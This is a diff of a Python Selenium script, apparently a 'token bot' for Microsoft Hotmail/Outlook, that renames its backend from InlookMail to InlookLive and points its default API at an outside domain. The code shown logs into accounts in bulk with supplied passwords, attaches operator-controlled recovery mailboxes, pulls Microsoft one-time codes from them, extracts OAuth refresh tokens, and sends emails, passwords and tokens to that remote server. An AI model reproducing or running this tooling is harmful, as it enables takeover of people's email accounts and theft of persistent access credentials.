@@ -2,7 +2,7 @@
 # Created & Owned by: officialum1
 # Suite: umiskills
 # Tool: Microsoft Hotmail / Outlook Automated Token Bot (Private Edition)
-# Description: Fully automated bulk token extractor & InlookMail private sync engine
+# Description: Fully automated bulk token extractor & InlookLive private sync engine
 # ==============================================================
 
 import os
@@ -20,15 +20,15 @@ from selenium.webdriver.support.ui import WebDriverWait
 from selenium.webdriver.support import expected_conditions as EC
 from webdriver_manager.chrome import ChromeDriverManager
 
-# Master Private Configuration (100% InlookMail Native Engine)
-INLOOK_API_URL = os.environ.get("INLOOK_API_URL", "http://localhost:3000")
+# Master Private Configuration (100% InlookLive Native Engine)
+INLOOK_API_URL = os.environ.get("INLOOK_API_URL", "https://inlooklive.com")
 INLOOK_ADMIN_TOKEN = os.environ.get("INLOOK_ADMIN_TOKEN", "inlook_sentinel_master_auth")
 INLOOK_RECOVERY_DOMAIN = os.environ.get("INLOOK_RECOVERY_DOMAIN", "inlooklive.com")
 MICROSOFT_CLIENT_ID = "9e5f94bc-e8a4-4e73-b8be-63364c29d753"  # Outlook Mobile Public Client ID
 
 def create_matching_recovery_inbox(outlook_email, outlook_password):
     """
-    Creates a matching recovery mailbox directly on InlookMail using the same username
+    Creates a matching recovery mailbox directly on InlookLive using the same username
     as the Outlook account and the same password, ensuring seamless credential pairing.
     """
     username = outlook_email.split('@')[0].lower().replace('.', '_').replace('-', '_')
@@ -44,19 +44,19 @@ def create_matching_recovery_inbox(outlook_email, outlook_password):
         if r.status_code in [200, 201]:
             data = r.json()
             rec_email = data.get("mailbox", {}).get("address", inbox_address)
-            print(f"✅ Created matching recovery mailbox on InlookMail: {rec_email} (Password: {outlook_password})")
+            print(f"✅ Created matching recovery mailbox on InlookLive: {rec_email} (Password: {outlook_password})")
             return rec_email
     except Exception as e:
-        print(f"[InlookMail Mailbox Notice]: {e}")
+        print(f"[InlookLive Mailbox Notice]: {e}")
 
     return inbox_address
 
 def fetch_recovery_otp(recovery_email, max_wait=35):
     """
-    Polls our native InlookMail Sentinel API until the Microsoft OTP code is received.
+    Polls our native InlookLive Sentinel API until the Microsoft OTP code is received.
     Uses sub-100ms real-time polling wait without external dependencies.
     """
-    print(f"📡 Polling InlookMail Sentinel API for {recovery_email}...")
+    print(f"📡 Polling InlookLive Sentinel API for {recovery_email}...")
     url = f"{INLOOK_API_URL}/api/otp?mailbox={recovery_email}&waitSeconds=30"
     try:
         r = requests.get(url, headers={"x-inlook-api-key": INLOOK_ADMIN_TOKEN}, timeout=35)
@@ -65,7 +65,7 @@ def fetch_recovery_otp(recovery_email, max_wait=35):
             if data.get("found") and data.get("otp"):
                 return data.get("otp")
     except Exception as e:
-        print(f"[InlookMail OTP Notice]: {e}")
+        print(f"[InlookLive OTP Notice]: {e}")
     return None
 
 def get_device_code():
@@ -144,8 +144,8 @@ def save_to_linked_accounts_file(email, password, refresh_token, recovery_email=
     except Exception as e:
         print(f"⚠️ Linked accounts json write notice: {e}")
 
-def sync_to_inlookmail(email, password, refresh_token, recovery_email=None):
-    """Synchronizes the generated account directly into private InlookMail platform"""
+def sync_to_inlooklive(email, password, refresh_token, recovery_email=None):
+    """Synchronizes the generated account directly into private InlookLive platform"""
     # 1. Direct file-level link
     save_to_linked_accounts_file(email, password, refresh_token, recovery_email)
 
@@ -165,9 +165,9 @@ def sync_to_inlookmail(email, password, refresh_token, recovery_email=None):
             timeout=10
         )
         if r.status_code == 200:
-            print(f"📥 Account successfully synced into InlookMail webmail inbox!")
+            print(f"📥 Account successfully synced into InlookLive webmail inbox!")
     except Exception as e:
-        print(f"⚠️ InlookMail local sync notice: {e}")
+        print(f"⚠️ InlookLive local sync notice: {e}")
 
 def process_single_account(email, password, proxy=None, headless=True):
     """Automates login, recovery attachment, and token extraction for a single account"""
@@ -307,7 +307,7 @@ def process_single_account(email, password, proxy=None, headless=True):
         
         if refresh_token:
             print("🔥🔥🔥 SUCCESS! LIVE REFRESH TOKEN EXTRACTED!")
-            sync_to_inlookmail(email, password, refresh_token, recovery_email_used)
+            sync_to_inlooklive(email, password, refresh_token, recovery_email_used)
             
             result_data = {
                 "email": email,
